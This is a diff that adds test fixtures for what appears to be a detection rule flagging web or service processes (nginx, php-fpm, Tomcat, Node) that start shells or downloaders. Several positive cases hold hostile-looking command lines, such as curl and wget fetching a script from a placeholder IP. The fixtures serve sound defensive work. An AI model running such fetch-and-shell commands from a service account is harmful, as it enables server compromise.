@@ -1,0 +1,7 @@
+{"name": "nginx worker starts a shell", "expected": true, "event": {"ParentImage": "/usr/sbin/nginx", "Image": "/bin/sh", "CommandLine": "sh -c id", "User": "www-data"}}
+{"name": "versioned php-fpm pool fetches a payload with curl", "expected": true, "event": {"ParentImage": "/usr/sbin/php-fpm8.2", "Image": "/usr/bin/curl", "CommandLine": "curl -s http://203.0.113.10/x.sh", "User": "www-data"}}
+{"name": "Tomcat under its service account starts bash", "expected": true, "event": {"ParentImage": "/usr/lib/jvm/java-17-openjdk-amd64/bin/java", "Image": "/usr/bin/bash", "CommandLine": "bash -c whoami", "User": "tomcat"}}
+{"name": "Node service account starts wget", "expected": true, "event": {"ParentImage": "/usr/bin/node", "Image": "/usr/bin/wget", "CommandLine": "wget -q http://203.0.113.10/a", "User": "node"}}
+{"name": "a developer's node process starts a shell, not a service account", "expected": false, "event": {"ParentImage": "/usr/bin/node", "Image": "/bin/bash", "CommandLine": "bash -c 'npm run build'", "User": "alice"}}
+{"name": "Jenkins agent java under its own account starts a shell", "expected": false, "event": {"ParentImage": "/usr/bin/java", "Image": "/bin/sh", "CommandLine": "sh -c 'make test'", "User": "jenkins"}}
+{"name": "nginx starts a child that is not a shell or downloader", "expected": false, "event": {"ParentImage": "/usr/sbin/nginx", "Image": "/usr/sbin/nginx", "CommandLine": "nginx -s reload", "User": "root"}}
